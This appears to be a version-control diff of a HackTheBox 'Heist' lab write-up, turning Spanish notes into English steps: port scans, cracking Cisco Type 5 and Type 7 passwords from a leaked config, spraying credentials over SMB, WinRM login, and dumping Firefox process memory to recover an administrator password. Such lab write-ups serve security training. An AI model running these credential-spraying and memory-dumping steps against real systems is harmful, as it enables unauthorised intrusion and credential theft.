@@ -1,5 +1,7 @@
 ---
-hidden: true
+description: >-
+  Heist HackTheBox Easy Windows machine writeup covering Cisco password
+  recovery, credential spraying, WinRM access, and Firefox memory analysis.
 icon: windows
 ---
 
@@ -10,12 +12,18 @@ icon: windows
 {% hint style="warning" %}
 **Skills:**
 
-*
+* Web enumeration with Gobuster
+* Cisco Type 5 and Type 7 password recovery
+* Credential validation with NetExec
+* WinRM access with Evil-WinRM
+* Process memory analysis with ProcDump
 {% endhint %}
 
-## Reconnaissance&#x20;
+## Reconnaissance
 
-creation espace de  travail&#x20;
+### Workspace setup
+
+Create folders for scan results, discovered content, scripts, and exploits.
 
 ```bash
 mkdir -p {nmap,content,script,exploit}
@@ -23,17 +31,19 @@ mkdir -p {nmap,content,script,exploit}
 
 <figure><img src="../../../.gitbook/assets/image (1608).png" alt=""><figcaption></figcaption></figure>
 
-scan nmao ports
+### Port discovery
+
+Run a full TCP scan to identify open ports.
 
 ```bash
 sudo nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.129.6.90 -oG allPorts
 ```
 
-port 443,80,135,5985,49669
+The scan exposes HTTP, RPC, SMB, WinRM, and a dynamic RPC port.
 
 <figure><img src="../../../.gitbook/assets/image (1622).png" alt=""><figcaption></figcaption></figure>
 
-scan version de ports
+Perform a targeted version scan against the discovered services.
 
 ```bash
 sudo nmap -sCV -p80,135,445,5985,49669 10.129.6.90 -oN targeted
@@ -41,13 +51,13 @@ sudo nmap -sCV -p80,135,445,5985,49669 10.129.6.90 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (1623).png" alt=""><figcaption></figcaption></figure>
 
-port 80&#x20;
+### Web enumeration
 
-hay un panel de login&#x20;
+Port `80` hosts a login panel.
 
 <figure><img src="../../../.gitbook/assets/image (1626).png" alt=""><figcaption></figcaption></figure>
 
-vamos a hacer fuzing con archvios php
+Enumerate PHP endpoints with Gobuster.
 
 ```bash
 gobuster dir -w `fzf-wordlists` -u http://10.129.6.90/ -x php -t 100
@@ -55,15 +65,15 @@ gobuster dir -w `fzf-wordlists` -u http://10.129.6.90/ -x php -t 100
 
 <figure><img src="../../../.gitbook/assets/image (1629).png" alt=""><figcaption></figcaption></figure>
 
-me encuentra archvios como issues pgp login attachment...&#x20;
+The scan reveals pages including `issues.php`, `login.php`, and `attachments.php`.
 
-si vamos a issues.php nos encontramos esto hay hazard escirbiendo un ticket a support admin que la configuracion de cisco o le va bien
+The `issues.php` page contains a ticket from Hazard to Support. It mentions a faulty Cisco configuration.
 
-y podemos merar el usausrio support admin y hazard
+The ticket also exposes the `hazard` and `support` usernames.
 
 <figure><img src="../../../.gitbook/assets/image (1631).png" alt=""><figcaption></figcaption></figure>
 
-aqui el contenido del atach&#x20;
+The attachment contains the Cisco configuration.
 
 ```wasm
 version 12.2
@@ -109,17 +119,17 @@ line vty 0 4
  transport input ssh
 ```
 
-aqui tenemos estas dos contrasseñañs&#x20;
+The configuration contains an `enable secret` hash and two Cisco Type 7 passwords.
 
 ```bash
 $1$pdQG$o8nrSzsGXeaduXrjlvKc91
 ```
 
-y esto da la contraseña : stealth1agent
+Cracking the Type 5 hash recovers `stealth1agent`.
 
 <figure><img src="../../../.gitbook/assets/image (1642).png" alt=""><figcaption></figcaption></figure>
 
-vemos que la conraseña es validad para el usuario hazard
+Validate the recovered password against SMB. It works for `hazard`.
 
 ```bash
 nxc smb 10.129.6.90 -u 'hazard' -p 'stealth1agent' --shares
@@ -127,17 +137,19 @@ nxc smb 10.129.6.90 -u 'hazard' -p 'stealth1agent' --shares
 
 <figure><img src="../../../.gitbook/assets/image (1653).png" alt=""><figcaption></figcaption></figure>
 
-nos conectamos con evil win rm&#x20;
+Attempt a WinRM session with the same credentials.
 
 ```wasm
 evil-winrm -u "hazard" -p "stealth1agent" -i "10.129.6.90"
 ```
 
-pero no podemos porque no somos admin&#x20;
+The connection fails because `hazard` lacks WinRM access.
 
 <figure><img src="../../../.gitbook/assets/image (1655).png" alt=""><figcaption></figcaption></figure>
 
-vamos a enumerar todos los usuarios&#x20;
+### User enumeration
+
+Use RID brute forcing to enumerate local users.
 
 {% code overflow="wrap" %}
 ```bash
@@ -145,32 +157,34 @@ netexec smb 10.129.6.90 -u "hazard" -p "stealth1agent" --rid-brute
 ```
 {% endcode %}
 
-recuperamos los usuarios&#x20;
+This returns the following users:
 
 * Hazard
 * Support
 * Chase
 * Jason
 
-vamos a crackear las otras dos contraseñas&#x20;
+### Cisco Type 7 password recovery
+
+Recover the remaining encrypted passwords from the configuration.
 
 ```
 username rout3r password 7 0242114B0E143F015F5D1E161713
 username admin privilege 15 password 7 02375012182C1A1D751618034F36415408
 ```
 
-si hacamos un busqueda en gogole cisco decrytpt password enpcntramos esta pagina&#x20;
+Use a Cisco Type 7 decoder to decrypt both values.
 
 {% embed url="https://password7decrypt.com/" %}
 
-y nos decyrpt las 2 contraseñas
+The decrypted passwords are:
 
 * $uperP@ssword
 * Q4)sJu\Y8qz\*A3?d
 
 <figure><img src="../../../.gitbook/assets/image (1660).png" alt=""><figcaption></figcaption></figure>
 
-vamos a probar todos los usuarios users.txt
+Create a list of candidate users.
 
 {% code overflow="wrap" %}
 ```bash
@@ -180,7 +194,7 @@ Jason
 ```
 {% endcode %}
 
-passwords
+Create a password list.
 
 {% code overflow="wrap" %}
 ```bash
@@ -189,7 +203,7 @@ Q4)sJu\Y8qz*A3?d
 ```
 {% endcode %}
 
-y probamso con nxc
+Test each user and password combination through SMB.
 
 {% code overflow="wrap" %}
 ```bash
@@ -197,14 +211,16 @@ nxc smb 10.129.6.90 -u users.txt -p passwords.txt
 ```
 {% endcode %}
 
-y pum vemos que el usuario chase tiene esta contraseña
+The results identify valid credentials for `Chase`:
 
 * Chase
 * Q4)sJu\Y8qz\*A3?d
 
 <figure><img src="../../../.gitbook/assets/image (1668).png" alt=""><figcaption></figcaption></figure>
 
-nos podemos conectar&#x20;
+### Initial access
+
+Connect as `Chase` through WinRM.
 
 {% code overflow="wrap" %}
 ```bash
@@ -214,29 +230,96 @@ evil-winrm -u 'Chase' -p 'Q4)sJu\Y8qz*A3?d' -i "10.129.6.90"
 
 <figure><img src="../../../.gitbook/assets/image (1669).png" alt=""><figcaption></figcaption></figure>
 
-tenemos el user.txt
+Retrieve the user flag.
 
 <figure><img src="../../../.gitbook/assets/image (1673).png" alt=""><figcaption></figcaption></figure>
 
 ### Privilege escalation
 
-si lanzamos winpeas
+Run `ps` and notice that Firefox is running.
 
-{% embed url="https://github.com/peass-ng/PEASS-ng/tree/master" %}
+```bash
+ps
+```
 
-nos detecta pque podemso dump las creds de firefox&#x20;
+<figure><img src="../../../.gitbook/assets/image.png" alt=""><figcaption></figcaption></figure>
 
-> Looking for Firefox DBs\
-> https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html#browsers-history\
-> Firefox credentials file exists at C:\Users\Chase\AppData\Roaming\Mozilla\Firefox\Profiles\77nc64t5.default\key4.db\
-> Run SharpWeb (https://github.com/djhohnstein/SharpWeb)
+An active browser process may contain credentials in memory.
 
-<figure><img src="../../../.gitbook/assets/image (1679).png" alt=""><figcaption></figcaption></figure>
+Use ProcDump to capture the Firefox process memory.
 
-y se encuentra en este path
+```bash
+wget https://download.sysinternals.com/files/Procdump.zip
+```
+
+{% embed url="https://download.sysinternals.com/files/Procdump.zip" %}
+
+<figure><img src="../../../.gitbook/assets/image (1).png" alt=""><figcaption></figcaption></figure>
+
+Upload `procdump64.exe` to the target.
+
+```bash
+upload /workspace/procdump64.exe
+```
+
+<figure><img src="../../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
+
+Dump the Firefox process.
+
+```bash
+.\procdump64.exe -accepteula -ma 3092 firefox_debug.dmp
+```
+
+<figure><img src="../../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
+
+Download the memory dump for local analysis.
+
+```bash
+download "C:/Users/Chase/Documents/firefox_debug.dmp" /workspace/firefox_debug.dmp
+```
+
+The download takes time because the dump is large.
+
+<figure><img src="../../../.gitbook/assets/image (4).png" alt=""><figcaption></figcaption></figure>
+
+Search the dump strings for password-related values instead of waiting for a full review.
+
+```bash
+strings firefox_debug.dmp | grep password
+```
+
+This reveals credentials for the administrative account.
+
+```bash
+admin@support.htb&login_password=4dD!5}x/re8]FBuZ
+```
+
+<figure><img src="../../../.gitbook/assets/image (5).png" alt=""><figcaption></figcaption></figure>
+
+Validate the recovered password against SMB.
+
+```bash
+nxc smb 10.129.6.90 -u "Administrator" -p "4dD!5}x/re8]FBuZ"
+```
+
+<figure><img src="../../../.gitbook/assets/image (1683).png" alt=""><figcaption></figcaption></figure>
+
+### Administrator access
+
+Connect through WinRM as `Administrator`.
 
 {% code overflow="wrap" %}
 ```bash
- C:\Users\Chase\AppData\Roaming\Mozilla\Firefox\Profiles\77nc64t5.default\key4.db
+evil-winrm -i '10.129.6.90' -u 'Administrator' -p '4dD!5}x/re8]FBuZ'
 ```
 {% endcode %}
+
+The session has administrator privileges.
+
+<figure><img src="../../../.gitbook/assets/image (1685).png" alt=""><figcaption></figcaption></figure>
+
+Retrieve the root flag.
+
+<figure><img src="../../../.gitbook/assets/image (1689).png" alt=""><figcaption></figcaption></figure>
+
+<figure><img src="../../../.gitbook/assets/image (1690).png" alt="" width="546"><figcaption></figcaption></figure>
